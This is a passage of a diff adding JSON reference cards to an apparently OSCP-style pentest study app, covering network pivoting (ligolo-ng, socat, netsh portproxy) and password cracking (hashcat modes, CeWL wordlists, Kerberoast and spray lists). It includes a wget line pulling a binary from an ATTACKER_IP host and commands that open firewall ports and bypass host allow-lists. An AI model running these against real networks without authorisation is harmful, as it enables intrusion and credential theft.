+    "explanation": "[LIGOLO PROXY] Add a listener on the first pivot host that forwards back to your proxy — this is what gives the second hop something to connect to"
+   },
+   {
+    "cmd": "ligolo-agent -connect PIVOT1_IP:11602 -ignore-cert",
+    "explanation": "Runs on the SECOND pivot. It connects to the first pivot's address on 11602, not to your Kali. PIVOT1_IP is a placeholder for the first pivot as the second host sees it"
+   },
+   {
+    "cmd": "sudo ip route add 10.10.0.0/24 dev ligolo",
+    "explanation": "[KALI] Route the deeper network. 10.10.0.0/24 is a placeholder for the second internal subnet"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Tunneling",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/tunneling-and-port-forwarding.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Ligolo-ng",
+    "url": "https://github.com/nicocha30/ligolo-ng"
+   },
+   {
+    "label": "chisel",
+    "url": "https://github.com/jpillora/chisel"
+   },
+   {
+    "label": "proxychains-ng",
+    "url": "https://github.com/rofl0r/proxychains-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Chisel: Pivoting into Subnetworks",
+    "url": "https://medium.com/@tamarisk/chisel-pivoting-techniques-moving-into-subnetworks-aee02e4598cd"
+   },
+   {
+    "label": "How to do Pivoting and Tunneling",
+    "url": "https://medium.com/@zoroya007/how-to-do-pivoting-and-tunneling-09111b2fac2c"
+   },
+   {
+    "label": "Port Forwarding & Tunnelling Cheatsheet",
+    "url": "https://www.hackingarticles.in/port-forwarding-tunnelling-cheatsheet/"
+   },
+   {
+    "label": "A Detailed Guide on Chisel",
+    "url": "https://www.hackingarticles.in/a-detailed-guide-on-chisel/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Chain a second tunnel through the first when the network you need is one hop further in than your pivot.",
+  "env": "either",
+  "expected": "The second agent appears as another joined session in the proxy. Selecting it and running ifconfig shows the deeper subnet, and after start plus the route, hosts in that second subnet answer a scan from Kali.",
+  "interpretation": "The second hop does not connect to your Kali — it connects to the first pivot, which relays through the tunnel you already have. That is the whole trick, and getting the address wrong in the second agent command is the usual failure. Treat PIVOT1_IP, 172.16.0.10 and 10.10.0.0/24 as placeholders for real addresses you read off the hosts, not as tokens the app substitutes. Before blaming a route, confirm which session's tunnel is currently started, because with two sessions it is easy to add a route for a subnet whose tunnel is not the active one. Add and verify one subnet at a time, and tear each route down when you leave that segment: overlapping routes through the same interface produce failures that look like filtering. ProxyJump solves a much narrower problem — it multi-hops an SSH session and nothing else — so use it to reach a deep SSH host, not as a substitute for a tunnel.",
+  "alternatives": [
+   {
+    "cmd": "ssh -J user1@$IP user2@172.16.0.10",
+    "explanation": "SSH ProxyJump: one command to reach an internal SSH host via the pivot, when you have SSH credentials on both hops",
+    "note": "Needs credentials on both hops and SSH open on both. It forwards your SSH session only, not other tools."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-3e",
+  "phase": "Reference: Pivoting & Tunneling",
+  "title": "socat relay & port forwarding",
+  "description": "socat is a versatile single binary for simple port forwards when you don't need a full tunnel.",
+  "commands": [
+   {
+    "cmd": "socat TCP-LISTEN:8080,fork TCP:172.16.0.10:80",
+    "explanation": "Runs ON THE PIVOT. Listen on 8080 and relay to the internal host's 80. 172.16.0.10 is a placeholder for the internal target"
+   },
+   {
+    "cmd": "wget http://ATTACKER_IP/socat -O /tmp/socat && chmod +x /tmp/socat",
+    "explanation": "Runs ON THE PIVOT (Linux). Pull a static socat binary across from your Kali HTTP server and make it executable"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Tunneling",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/tunneling-and-port-forwarding.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "socat",
+    "url": "http://www.dest-unreach.org/socat/"
+   },
+   {
+    "label": "chisel",
+    "url": "https://github.com/jpillora/chisel"
+   }
+  ],
+  "guides": [
+   {
+    "label": "6 Methods to Set Up a Network Pivot",
+    "url": "https://medium.com/learning-cybersecurity/6-methods-to-setup-a-network-pivot-5a0c73b2ea94"
+   },
+   {
+    "label": "Socat for Pentester",
+    "url": "https://www.hackingarticles.in/socat-for-pentester/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Relay a single TCP port through a host when you need one service, not a whole tunnel.",
+  "env": "either",
+  "expected": "socat prints nothing when it works; a bound listener and a connection that reaches the far service is the result. A port already in use gives \"Address already in use\", and a blocked path gives a connection refused or a hang on the client side.",
+  "interpretation": "This is the cheap option: one binary, one port, no SOCKS and no routing. The cost is that it is one port — each service you want needs its own relay and its own listening port, and the listening port has to be reachable inbound on the pivot, which is often the part that is actually blocked. The internal addresses here are placeholders for the host you cannot reach directly. Two practical details save time: fork is required or the relay dies after the first connection, and reuseaddr lets you restart on the same port instead of waiting out the TIME_WAIT. The subtle one is authentication through a relay: anything that ties credentials to a hostname — Kerberos in particular — fails when you connect to 127.0.0.1, so a relayed SMB or MSSQL session wants NTLM or local authentication. If you need to scan rather than reach one service, this is the wrong tool; use a routed tunnel.",
+  "alternatives": [
+   {
+    "cmd": "socat TCP-LISTEN:445,fork TCP:172.16.0.10:445",
+    "explanation": "Relay SMB, then point impacket at 127.0.0.1 through the relay",
+    "note": "Authenticating to a relayed SMB port through localhost breaks Kerberos, which is name-based. Use NTLM or local auth through a relay."
+   },
+   {
+    "cmd": "socat TCP-LISTEN:3389,reuseaddr,fork TCP:172.16.0.10:3389",
+    "explanation": "Relay RDP, then point xfreerdp at the relay. reuseaddr lets you restart it without waiting for the socket to clear"
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-3f",
+  "phase": "Reference: Pivoting & Tunneling",
+  "title": "netsh portproxy — native Windows port forward (no upload)",
+  "description": "Windows-native TCP forwarder: turn a compromised Windows host into a relay WITHOUT uploading any tool. Perfect when you have command exec on a Windows box and need to reach a single service on a host only IT can talk to — e.g. a DB bound to the internal subnet, or one whose firewall / ACL / DB-GRANT only allows that host. The forwarded connection originates from the pivot host's IP, so it passes host-based allow-lists that reject your Kali directly. Needs local admin (for the firewall rule) and the IP Helper service (iphlpsvc, on by default).",
+  "commands": [
+   {
+    "cmd": "netsh interface portproxy add v4tov4 listenport=13306 listenaddress=0.0.0.0 connectport=3306 connectaddress=INTERNAL_IP",
+    "explanation": "Forward <pivot>:13306 to INTERNAL_IP:3306. INTERNAL_IP is a placeholder for the internal service's address. From Kali you then connect to <pivot>:13306"
+   },
+   {
+    "cmd": "netsh advfirewall firewall add rule name=\"pp\" dir=in action=allow protocol=TCP localport=13306",
+    "explanation": "Open the listening port in the host firewall so your Kali can reach it. This is the step that needs local admin"
+   },
+   {
+    "cmd": "netsh interface portproxy show all",
+    "explanation": "Verify the forward exists. An empty table means the add silently failed"
+   }
+  ],
+  "guides": [
+   {
+    "title": "Portproxy vs Ligolo — when to use which",
+    "text": "netsh portproxy forwards ONE port and needs no upload — ideal for surgically reaching a single internal service (a DB, a web-admin port) from a Windows foothold you only have command exec on. Ligolo/chisel give you a full SOCKS tunnel for scanning whole subnets. Reach for portproxy when you need one port fast; reach for ligolo when you need broad access."
+   },
+   {
+    "title": "Why the relay beats connecting direct",
+    "text": "The forwarded connection leaves the pivot host from ITS IP, so host-based allow-lists accept it — e.g. a MariaDB/MSSQL GRANT or a firewall that only permits that internal host. Connecting straight from Kali is rejected (wrong source IP); through the relay it succeeds. Verified on an exam-style set: a DB that refused the Kali IP accepted the relayed connection."
+   },
+   {
+    "title": "Requirements & gotchas",
+    "text": "Needs local admin to add the firewall rule, and the IP Helper service (iphlpsvc) running (default on). listenaddress=0.0.0.0 listens on all interfaces. Always clean up with 'portproxy reset' (and delete the firewall rule) before you leave the box."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Tunneling",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/tunneling-and-port-forwarding.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "netsh (built-in)",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/tunneling-and-port-forwarding.html"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Turn a Windows host into a relay for one internal service without uploading anything, so the connection arrives from that host's own address.",
+  "env": "windows",
+  "expected": "netsh interface portproxy show all prints a v4tov4 table with your listen address and port against the connect address and port. From Kali, connecting to the pivot's listening port then behaves exactly like connecting to the internal service.",
+  "interpretation": "The reason to reach for this over a tunnel is the source address. The relayed connection leaves the pivot from that host's own IP, so a host-based allow-list — a database GRANT tied to a host, or a firewall rule that only permits that internal machine — accepts it where a direct connection from your Kali is rejected. That makes it the right tool for surgically reaching one service you know exists, and the wrong tool for exploring, since each rule carries exactly one port. Requirements are small but absolute: local admin for the firewall rule, and the IP Helper service running. Always verify with show all rather than assuming the add worked, because a failed add is quiet. These rules survive a reboot, so remove them — and the firewall rule — before you leave the host.",
+  "alternatives": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -x 'netsh interface portproxy add v4tov4 listenport=13306 listenaddress=0.0.0.0 connectport=3306 connectaddress=INTERNAL_IP'",
+    "explanation": "Set the whole thing up remotely through command execution, with no interactive shell. Afterwards: mysql -h $IP -P 13306 -u <dbuser> -p"
+   },
+   {
+    "cmd": "netsh interface portproxy delete v4tov4 listenport=13306 listenaddress=0.0.0.0",
+    "explanation": "CLEANUP: remove this one forward",
+    "note": "portproxy entries persist across a reboot, so cleaning up matters."
+   },
+   {
+    "cmd": "netsh interface portproxy reset",
+    "explanation": "CLEANUP: remove every portproxy rule on the host",
+    "note": "Removes every rule including any that were already there before you arrived."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-4",
+  "phase": "Reference: Password Cracking",
+  "title": "Hashcat modes & cracking",
+  "description": "Know the hash mode numbers. Use rules to extend wordlists. Always try rules — they dramatically improve crack rates.",
+  "commands": [
+   {
+    "cmd": "hashid2 '<HASH>'",
+    "explanation": "Identify first: hashid2 prints the -m mode, whether to crack or pass-the-hash, and a ready-to-run command. The wrong -m is the usual reason a crack 'fails'",
+    "note": "hashid2 prints coloured text — do NOT redirect it into a hash file. Use hashid2 -c '<hash>' to identify and crack in one shot; it writes the raw hash file itself."
+   },
+   {
+    "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "NTLM (mode 1000) — what you get out of the SAM or impacket-secretsdump. Straight rockyou pass"
+   },
+   {
+    "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
+    "explanation": "Same NTLM hash with a rule file. best66 mutates every candidate, so it costs ~66x the time but catches Password1!, Summer2024 and friends"
+   }
+  ],
+  "links": [
+   {
+    "label": "Hashcat Wiki",
+    "url": "https://hashcat.net/wiki/"
+   },
+   {
+    "label": "HackTricks – Brute Force",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/brute-force.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "hashcat",
+    "url": "https://github.com/hashcat/hashcat"
+   },
+   {
+    "label": "John the Ripper",
+    "url": "https://github.com/openwall/john"
+   },
+   {
+    "label": "SecLists",
+    "url": "https://github.com/danielmiessler/SecLists"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux for OSCP IV: Crack Archives",
+    "url": "https://medium.com/@drenfermo/linux-for-oscp-and-beyond-iv-compress-view-uncompress-and-crack-compressed-files-in-linux-ade6935806fb"
+   },
+   {
+    "label": "How to Use Hashcat",
+    "url": "https://www.stationx.net/how-to-use-hashcat/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Pick the hashcat mode that matches the hash in front of you, and decide whether rules are worth the extra time.",
+  "env": "kali",
+  "expected": "hashcat prints a status block and, on a hit, the hash followed by a colon and the plaintext, then \"Status...: Cracked\". A completed run with no hit says \"Exhausted\". A wrong mode usually gives \"Token length exception\" or \"No hashes loaded\" rather than a silent failure.",
+  "interpretation": "The mode number is the whole game here: hashcat refuses a hash that does not fit the mode's shape, so \"Token length exception\" means you chose the wrong -m or your hash file has extra text in it (a header, a username column, a colour escape from a pipe). The dangerous case is the one where the shape fits but the algorithm is wrong — a 32-hex string is valid for both MD5 (0) and NTLM (1000), so context decides: out of a SAM dump or secretsdump it is NTLM, out of a web database it is MD5. Note that mode 1000 (NTLM) and mode 5600 (NetNTLMv2) are different things that are easy to confuse: 1000 is the stored account hash you can also pass with pass-the-hash, 5600 is a network authentication capture that is only useful cracked or relayed. Some hashes are not worth attacking at all. A machine account hash (the account name ends in $) is a long random machine-generated password — it will not crack, so pass it or use it for Kerberos instead. Rules are the single biggest win on human-chosen passwords, but they multiply runtime, so apply them to NTLM and skip them on bcrypt. \"Exhausted\" is a real result: rockyou plus best66 failing usually means the password is not in the wordlist, and the intended path is pass-the-hash or another credential, not a bigger wordlist.",
+  "alternatives": [
+   {
+    "cmd": "hashcat -m 0 hashes.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "MD5 (mode 0) — web application databases and older home-grown auth"
+   },
+   {
+    "cmd": "hashcat -m 1800 hashes.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "sha512crypt (mode 1800) — a $6$ line out of /etc/shadow"
+   },
+   {
+    "cmd": "hashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "Kerberos TGS-REP / Kerberoast (mode 13100)"
+   },
+   {
+    "cmd": "hashcat -m 18200 hashes.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "Kerberos AS-REP roast (mode 18200)"
+   },
+   {
+    "cmd": "hashcat -m 3200 hashes.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "bcrypt (mode 3200) — deliberately slow by design",
+    "note": "bcrypt is orders of magnitude slower than NTLM. In a VM with no GPU, one straight rockyou pass is realistically all you get — do not queue rules behind it."
+   },
+   {
+    "cmd": "hashcat -m 500 hashes.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "md5crypt (mode 500) — an older /etc/shadow line starting $1$"
+   },
+   {
+    "cmd": "john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt",
+    "explanation": "John the Ripper auto-detects the format, so it is the fast way to crack something when you do not know the mode"
+   },
+   {
+    "cmd": "hashcat -m 5600 hashes.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "NetNTLMv2 (mode 5600) — a Responder or relay capture, not a hash you can pass"
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-4a",
+  "phase": "Reference: Password Cracking",
+  "title": "Custom wordlists & rules",
+  "description": "Rockyou doesn't always work. Build custom wordlists from the target website. CeWL is essential for OSCP.",
+  "commands": [
+   {
+    "cmd": "cewl http://$IP -d 3 -m 5 --with-numbers -w custom-words.txt",
+    "explanation": "Scrape the target web site for candidate words, including ones with digits in them. Depth 3, minimum length 5"
+   },
+   {
+    "cmd": "hashcat -m 1000 hashes.txt custom-words.txt -r /usr/share/hashcat/rules/best66.rule -r /usr/share/hashcat/rules/toggles1.rule",
+    "explanation": "Crack with the scraped list and two stacked rule files. A few hundred relevant words plus heavy mutation beats rockyou on a company-flavoured password"
+   },
+   {
+    "cmd": "hashid '<hash>'",
+    "explanation": "Fallback identifier if hashid2 is not present. Confirm its guess by shape before trusting a mode"
+   },
+   {
+    "cmd": "hash-identifier",
+    "explanation": "Interactive identifier — paste the hash at its prompt. Same job as hashid, older ranking"
+   }
+  ],
+  "links": [
+   {
+    "label": "Hashcat Wiki",
+    "url": "https://hashcat.net/wiki/"
+   },
+   {
+    "label": "HackTricks – Brute Force",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/brute-force.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "CeWL",
+    "url": "https://github.com/digininja/CeWL"
+   },
+   {
+    "label": "OneRuleToRuleThemStill",
+    "url": "https://github.com/stealthsploit/OneRuleToRuleThemStill"
+   },
+   {
+    "label": "crunch / wordlist tools",
+    "url": "https://github.com/crunchsec/crunch"
+   }
+  ],
+  "guides": [
+   {
+    "label": "How to Use Hashcat",
+    "url": "https://www.stationx.net/how-to-use-hashcat/"
+   },
+   {
+    "label": "Beginner's Guide to John the Ripper",
+    "url": "https://www.hackingarticles.in/beginner-guide-john-the-ripper-part-1/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Build a target-specific wordlist when rockyou has already been exhausted, so you are guessing with the target's own vocabulary.",
+  "env": "kali",
+  "interpretation": "This card is for after rockyou has failed, not instead of it. CeWL fetches the site over HTTP, so it needs the web service to be up and reachable; on an authenticated or JavaScript-heavy app it will come back with very little, and a short list is a signal to read the pages by hand instead. The output is unsorted raw words — it does not include the obvious mutations, which is why the rules are not optional here. Stacking two -r files applies every combination of the two rule sets, so the candidate count is the product, not the sum: that is fine on a 300-word list and unusable on rockyou. The username and spray lines solve a different problem from cracking: they build inputs for online attacks, where lockout policy and thread count matter far more than keyspace.",
+  "alternatives": [
+   {
+    "cmd": "cewl http://$IP -d 3 -m 5 -w custom-words.txt",
+    "explanation": "Same scrape without --with-numbers — slightly cleaner list, misses words like 'acme2024'"
+   },
+   {
+    "cmd": "john --wordlist=custom-words.txt --rules=All hashes.txt",
+    "explanation": "John with its full rule set on the custom list — much slower, far more candidates per word",
+    "note": "--rules=All is the slowest option on this card. Use it on a short list, never on rockyou."
+   },
+   {
+    "cmd": "username-anarchy --input-file names.txt > usernames.txt",
+    "explanation": "Turn a list of real names into username permutations (john.doe, j.doe, jdoe) for spraying",
+    "note": "username-anarchy is not installed on a default Kali — check with `which username-anarchy` before you rely on it."
+   },
+   {
+    "cmd": "sed 's/$/:password123/' users.txt > user-pass-pairs.txt",
+    "explanation": "Attach one password to every username to build a user:password spray list",
+    "note": "One password across many accounts is a spray, so check the lockout policy first. Watch out that sed appends to every line including a trailing blank one."
+   }
+  ],
+  "install": "username-anarchy is not in a stock Kali install: git clone https://github.com/urbanadventurer/username-anarchy and run it from the clone directory."
+ },
+ {
+  "id": "v3-pwd-0",
+  "phase": "Reference: Password Cracking",
+  "title": "Hash identification",
+  "description": "Before cracking, identify the hash type. The first characters, length, and format tell you what algorithm was used. Wrong mode = wasted time.",
+  "commands": [
+   {
+    "cmd": "hashid2 '<HASH>'",
+    "explanation": "Identify it: prints the -m mode, whether to crack or pass-the-hash, and ready-to-run commands. Read the output, do not redirect it"
+   },
+   {
+    "cmd": "hashid2 -c '<HASH>'",
+    "explanation": "Identify and crack in one shot (rockyou plus best66 rules). Prints the plaintext, or tells you to pass the hash instead. It writes the hash file itself so there is nothing to fumble"
+   }
+  ],
+  "links": [
+   {
+    "label": "Hashcat Wiki",
+    "url": "https://hashcat.net/wiki/"
+   },
+   {
+    "label": "HackTricks – Brute Force",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/brute-force.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Name-That-Hash",
+    "url": "https://github.com/HashPals/Name-That-Hash"
+   },
+   {
+    "label": "hashID",
+    "url": "https://github.com/psypanda/hashID"
+   }
+  ],
+  "guides": [
+   {
+    "title": "hashid2 IDENTIFIES — use -c to crack",
+    "text": "hashid2 is read-only: it identifies and prints commands. Do NOT redirect its output (hashid2 '...' > file) or prepend it to a command (hashid2 echo '...' > file) — that dumps its colored output into your hash file and hashcat throws 'Token length exception'. To actually crack, run hashid2 -c '<hash>' — it saves just the raw hash for you."
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish what this hash actually is and therefore whether cracking it is worth any time at all, or whether it should be passed instead.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A hash in hand — from secretsdump, /etc/shadow, a config file or a database dump"
+   }
+  ],
+  "expected": "hashid2 prints the identified type, the hashcat mode and a suggested command; with -c it either prints the recovered plaintext or states that it was not cracked. hashcat --identify prints a list of candidate modes. The shape itself is the result: $6$... is sha512crypt, 32 hex is NTLM or MD5, user::DOMAIN:<challenge>:<blob> is NetNTLMv2, $krb5tgs$ / $krb5asrep$ are Kerberos.",
+  "interpretation": "The decision this card exists for is not \"which mode\" but \"crack, pass, or leave it\". An NT hash can be used directly with pass-the-hash, so cracking it is optional and often a waste of exam time. A machine account hash (account name ending in $) is a random machine-generated password and will not crack — treat identifying one as a completed check with a negative cracking answer. Domain cached credentials (DCC2/mscash2) are deliberately slow and at any realistic scale will not finish inside the exam, so note them and move on. bcrypt is the same story in a web context. The ambiguity that actually bites is 32 hex characters: MD5 and NTLM are indistinguishable by shape, so let the source decide — SAM or secretsdump means NTLM, a web application table means MD5. The other recurring self-inflicted failure is documented in this task's own note: hashid2 prints formatted, coloured text, so redirecting it into a hash file produces a file hashcat rejects with \"Token length exception\". Use -c when you want it to write the hash file itself.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Type and mode identified and the hash is a realistic crack target — hand it to the cracking workflow"
+   },
+   {
+    "set": "done_none",
+    "when": "Identified, and cracking is not worthwhile (machine account, DCC2 at scale, bcrypt with no GPU) — the check is COMPLETE, pass the hash or move on"
+   },
+   {
+    "set": "review",
+    "when": "Several modes match the same string and the source does not settle it — try the most likely mode briefly rather than guessing for long"
+   },
+   {
+    "set": "blocked",
+    "when": "The tool errors or hashcat reports a token length exception — the file contains more than the bare hash; fix the file, this is not a result"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "hash-identifier",
+    "explanation": "Interactive identifier — paste the hash at the prompt",
+    "note": "Interactive only, so it is awkward inside a script or a one-liner."
+   },
+   {
+    "cmd": "hashcat --identify hash.txt",
+    "explanation": "hashcat's own identification, listing candidate modes with confidence",
+    "note": "Often returns several candidate modes for the same string — it narrows the field, it does not decide for you."
+   },
+   {
+    "cmd": "echo '$1$ = md5crypt | $5$ = sha256crypt | $6$ = sha512crypt | $2a$/$2b$ = bcrypt | $y$ = yescrypt'",
+    "explanation": "Linux shadow prefixes, worth memorising — the prefix alone gives you the mode"
+   },
+   {
+    "cmd": "echo 'LM=32hex(uppercase) | NTLM=32hex | NTLMv2=username::domain:challenge:hash | Kerberos=$krb5tgs$ or $krb5asrep$'",
+    "explanation": "Windows and AD hash shapes, for recognising a capture by its format"
+   }
+  ]
+ },
+ {
+  "id": "v3-pwd-1",
+  "phase": "Reference: Password Cracking",
+  "title": "Hashcat modes — complete reference table",
+  "description": "You will waste exam time if you don't know the mode number. This table covers the host and web hash types you'll meet most often on the OSCP — the AD and Kerberos modes are on the next card.",
+  "commands": [
+   {
+    "cmd": "hashcat -m 1000 hash.txt wordlist.txt",
+    "explanation": "NTLM (mode 1000) — Windows SAM, impacket-secretsdump output. The one you will type most"
+   },
+   {
+    "cmd": "hashcat -m 1800 hash.txt wordlist.txt",
+    "explanation": "sha512crypt (mode 1800) — a $6$ line from a modern /etc/shadow"
+   }
+  ],
+  "links": [
+   {
+    "label": "Hashcat Wiki",
+    "url": "https://hashcat.net/wiki/"
+   },
+   {
+    "label": "HackTricks – Brute Force",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/brute-force.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "hashcat",
+    "url": "https://github.com/hashcat/hashcat"
+   }
+  ],
+  "guides": [
+   {
+    "label": "How to Use Hashcat",
+    "url": "https://www.stationx.net/how-to-use-hashcat/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Look up the mode number for a host or web application hash without guessing.",
+  "env": "kali",
+  "expected": "A successful run ends with the hash, a colon and the plaintext, and \"Status...: Cracked\". A finished run with no match says \"Exhausted\". Wrong mode gives \"Token length exception\" or \"No hashes loaded\".",
+  "interpretation": "For the Linux formats the prefix is the answer and you do not need a tool: $1$ is md5crypt (500), $5$ is sha256crypt, $6$ is sha512crypt (1800), $2a$/$2b$ is bcrypt (3200). The unprefixed ones are the ambiguous ones — 32 hex is MD5 or NTLM, 40 hex is SHA-1, and only the source tells you which, so record where the hash came from along with the hash itself. The three fast modes here (0, 100, 1000) will chew rockyou in seconds, which means a failure is a real answer about the password rather than about your hardware; the three slow ones (500, 1800, 3200) are the opposite, and on those a lack of progress mostly tells you about your VM.",
+  "alternatives": [
+   {
+    "cmd": "hashcat -m 0 hash.txt wordlist.txt",
+    "explanation": "MD5 (mode 0) — web application databases, older systems"
+   },
+   {
+    "cmd": "hashcat -m 100 hash.txt wordlist.txt",
+    "explanation": "SHA-1 (mode 100) — web applications"
+   },
+   {
+    "cmd": "hashcat -m 500 hash.txt wordlist.txt",
+    "explanation": "md5crypt (mode 500) — a $1$ line from an older /etc/shadow"
+   },
+   {
+    "cmd": "hashcat -m 3200 hash.txt wordlist.txt",
+    "explanation": "bcrypt (mode 3200) — $2a$ / $2b$ / $2y$, common in web applications and WordPress",
+    "note": "bcrypt has a deliberately high work factor. Expect a very low hash rate without a GPU, so budget one straight wordlist pass and nothing more."
+   }
+  ]
+ },
+ {
+  "id": "v3-pwd-2",
+  "phase": "Reference: Password Cracking",
+  "title": "AD & Kerberos hash modes",
+  "description": "Active Directory uses specific hash formats for Kerberoast, AS-REP roast, NTLMv1/v2 captured by Responder, and NetNTLM from relay attacks.",
+  "commands": [
+   {
+    "cmd": "hashcat -m 5600 hash.txt wordlist.txt",
+    "explanation": "NetNTLMv2 (mode 5600) — a Responder or relay capture. The most common network hash you will see"
+   },
+   {
+    "cmd": "hashcat -m 13100 hash.txt wordlist.txt",
+    "explanation": "Kerberos TGS-REP (mode 13100) — Kerberoast output from GetUserSPNs or nxc --kerberoasting"
+   },
+   {
+    "cmd": "hashcat -m 18200 hash.txt wordlist.txt",
+    "explanation": "Kerberos AS-REP (mode 18200) — AS-REP roast output from an account with pre-authentication disabled"
+   }
+  ],
+  "links": [
+   {
+    "label": "Hashcat Wiki",
+    "url": "https://hashcat.net/wiki/"
+   },
+   {
+    "label": "HackTricks – Brute Force",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/brute-force.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "hashcat",
+    "url": "https://github.com/hashcat/hashcat"
+   },
+   {
+    "label": "John the Ripper",
+    "url": "https://github.com/openwall/john"
+   },
+   {
+    "label": "Rubeus",
+    "url": "https://github.com/GhostPack/Rubeus"
+   }
+  ],
+  "guides": [
+   {
+    "label": "How to Use Hashcat",
+    "url": "https://www.stationx.net/how-to-use-hashcat/"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Map an AD or Kerberos hash to its hashcat mode, and judge whether that particular hash is worth cracking.",
+  "env": "kali",
+  "expected": "A cracked Kerberos hash prints the long $krb5tgs$ or $krb5asrep$ blob, a colon, then the plaintext password. NetNTLMv2 prints the user::DOMAIN:... blob and the plaintext. Everything else is \"Exhausted\".",
+  "interpretation": "Two of these hash types are not credentials in the pass-the-hash sense. NetNTLMv2 (5600) is a challenge-response capture: you cannot pass it, you either crack it or relay it while the authentication is still live, so a failed crack means that capture is spent. The Kerberos modes are tied to the ticket's encryption type — 13100 is the RC4 form of a TGS-REP, which is what the common roasting tools request, and a ticket issued with AES encryption will not load under 13100 at all. The judgement call that saves the most time: a Kerberoasted hash for a computer account (name ending in $) will never crack, because the password is a long random value the machine generated; only user service accounts with human-chosen passwords are real targets, so filter the roast output on that before you start. AS-REP roasting (18200) is attractive because it needs no credential at all, but the hash is still only as crackable as the user's password. Rules help here as anywhere, but each Kerberos candidate costs far more than an NTLM one, so start with straight rockyou and add rules only if the hash looks like a plausible human password.",
+  "alternatives": [
+   {
+    "cmd": "hashcat -m 5500 hash.txt wordlist.txt",
+    "explanation": "NetNTLMv1 (mode 5500) — only seen on older or deliberately downgraded configurations",
+    "note": "NetNTLMv1 is rare on anything current. If you have it, it is because the host was configured to accept the downgrade."
+   },
+   {
+    "cmd": "hashcat -m 1000 hash.txt wordlist.txt -r /usr/share/hashcat/rules/best66.rule -r /usr/share/hashcat/rules/toggles1.rule",
+    "explanation": "Stacked rules on an NTLM hash — two rule files, so the candidate count is the product of both",
+    "note": "Stacking is for the fast modes. On a Kerberos or NetNTLMv2 hash it is far slower per candidate than on raw NTLM."
+   }
+  ]
+ },
+ {
+  "id": "v3-pwd-3",
+  "phase": "Reference: Password Cracking",
+  "title": "Offline cracking workflow",
+  "description": "Systematic approach: identify → straight wordlist → add rules → custom wordlist from target → combine. Don't brute force blindly — be smart about it.",
+  "commands": [
+   {
+    "cmd": "hashcat -m <MODE> hash.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "Step 1: straight rockyou. Cheap, fast on the fast modes, and it is what the majority of deliberately weak passwords are drawn from"
+   },
+   {
+    "cmd": "hashcat -m <MODE> hash.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
+    "explanation": "Step 2: rockyou plus best66, which covers the obvious mutations (Password1!, p@ssw0rd, Summer2024)"
+   },
+   {
+    "cmd": "cewl http://$IP -d 3 -m 5 --with-numbers -w cewl-words.txt",
+    "explanation": "Step 3: build a wordlist out of the target's own web site — company, product and place names rockyou has never heard of"
+   },
+   {
+    "cmd": "hashcat -m <MODE> hash.txt cewl-words.txt -r /usr/share/hashcat/rules/best66.rule",
+    "explanation": "Step 4: the custom list with rules, which is what catches CompanyName2024!"
+   }
+  ],
+  "links": [
+   {
+    "label": "Hashcat Wiki",
+    "url": "https://hashcat.net/wiki/"
+   },
+   {
+    "label": "HackTricks – Brute Force",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/brute-force.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "hashcat",
+    "url": "https://github.com/hashcat/hashcat"
+   },
+   {
+    "label": "John the Ripper",
+    "url": "https://github.com/openwall/john"
+   },
+   {
+    "label": "SecLists",
+    "url": "https://github.com/danielmiessler/SecLists"
+   },
+   {
+    "label": "OneRuleToRuleThemStill",
+    "url": "https://github.com/stealthsploit/OneRuleToRuleThemStill"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux for OSCP IV: Crack Archives",
